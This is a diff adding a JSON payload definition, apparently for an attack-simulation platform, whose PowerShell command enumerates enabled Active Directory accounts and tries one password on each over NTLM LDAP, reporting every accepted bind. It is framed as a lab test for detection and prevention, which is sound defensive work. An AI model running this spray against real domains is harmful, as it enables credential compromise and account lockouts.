@@ -1,0 +1,40 @@
+{
+  "command_content": "$ErrorActionPreference = 'Stop'\n$password = '#{password}'\n$maxAccounts = [int]'#{max_accounts}'\n\ntry {\n  $root = [ADSI]''\n  $nc = [string]$root.distinguishedName\n} catch {\n  Write-Output 'SPRAY_STATUS=NO_DIRECTORY'\n  exit 0\n}\nif ([string]::IsNullOrWhiteSpace($nc)) { Write-Output 'SPRAY_STATUS=NO_DIRECTORY'; exit 0 }\n$domain = (($nc -split ',') | Where-Object { $_.Trim().StartsWith('DC=') } | ForEach-Object { $_.Trim().Substring(3) }) -join '.'\nif ([string]::IsNullOrWhiteSpace($domain)) { $domain = $env:UserDnsDomain }\nif ([string]::IsNullOrWhiteSpace($domain)) { Write-Output 'SPRAY_STATUS=NOT_DOMAIN_JOINED'; exit 0 }\nWrite-Output (\"SPRAY_STATUS=running domain=\" + $domain + \" naming_context=\" + $nc)\n\ntry {\n  $searcher = New-Object System.DirectoryServices.DirectorySearcher([ADSI](\"LDAP://\" + $nc))\n  $searcher.Filter = '(&(sAMAccountType=805306368)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))'\n  $searcher.PageSize = 100\n  $searcher.SizeLimit = $maxAccounts\n  [void]$searcher.PropertiesToLoad.Add('samaccountname')\n  $users = @($searcher.FindAll() | ForEach-Object { [string]$_.Properties['samaccountname'][0] } | Where-Object { $_ } | Select-Object -First $maxAccounts)\n} catch {\n  Write-Output (\"SPRAY_STATUS=ENUMERATION_FAILED detail=\" + $_.Exception.Message)\n  exit 0\n}\nWrite-Output (\"SPRAY_ACCOUNTS=\" + $users.Count)\nif ($users.Count -eq 0) { Write-Output 'SPRAY_STATUS=NO_ACCOUNTS'; exit 0 }\n\n[System.Reflection.Assembly]::LoadWithPartialName(\"System.DirectoryServices.Protocols\") | Out-Null\n$di = New-Object System.DirectoryServices.Protocols.LdapDirectoryIdentifier($domain, 389)\n$accepted = 0\nforeach ($user in $users) {\n  $credz = New-Object System.Net.NetworkCredential($user, $password, $domain)\n  $conn = New-Object System.DirectoryServices.Protocols.LdapConnection($di, $credz, [System.DirectoryServices.Protocols.AuthType]::Ntlm)\n  try {\n    $conn.Bind()\n    $accepted++\n    Write-Output (\"SPRAY_RESULT account=\" + $user + \" bind=ACCEPTED\")\n  } catch {\n    Write-Output (\"SPRAY_RESULT account=\" + $user + \" bind=REJECTED\")\n  } finally {\n    try { $conn.Dispose() } catch { }\n  }\n}\nWrite-Output (\"SPRAY_STATUS=done attempted=\" + $users.Count + \" accepted=\" + $accepted)\nexit 0\n",
+  "command_executor": "psh",
+  "payload_arguments": [
+    {
+      "default_value": "LabSprayTest-2026!",
+      "description": "Single non-production password tried once per account",
+      "key": "password",
+      "type": "text"
+    },
+    {
+      "default_value": "25",
+      "description": "Upper bound on the number of accounts sprayed",
+      "key": "max_accounts",
+      "type": "text"
+    }
+  ],
+  "payload_attack_patterns": [
+    "T1110.003"
+  ],
+  "payload_description": "Derives the Active Directory DNS domain from the default naming context the directory returns for the host, enumerates a bounded number of enabled domain accounts through a directory search, and sends one NTLM LDAP bind per account with a single non-production password. Each attempt writes a failed-logon event on the domain controller and increments that account's bad-password counter. Prints one status line per account and a summary.",
+  "payload_domains": [
+    {
+      "domain_color": "#389CFF",
+      "domain_name": "Endpoint"
+    }
+  ],
+  "payload_elevation_required": false,
+  "payload_execution_arch": "ALL_ARCHITECTURES",
+  "payload_expectations": [
+    "DETECTION",
+    "PREVENTION"
+  ],
+  "payload_external_id": "3d8799ad-a0a6-5af4-b881-cacc626dce57",
+  "payload_name": "Password spray domain accounts over LDAP",
+  "payload_platforms": [
+    "Windows"
+  ],
+  "payload_type": "Command"
+}
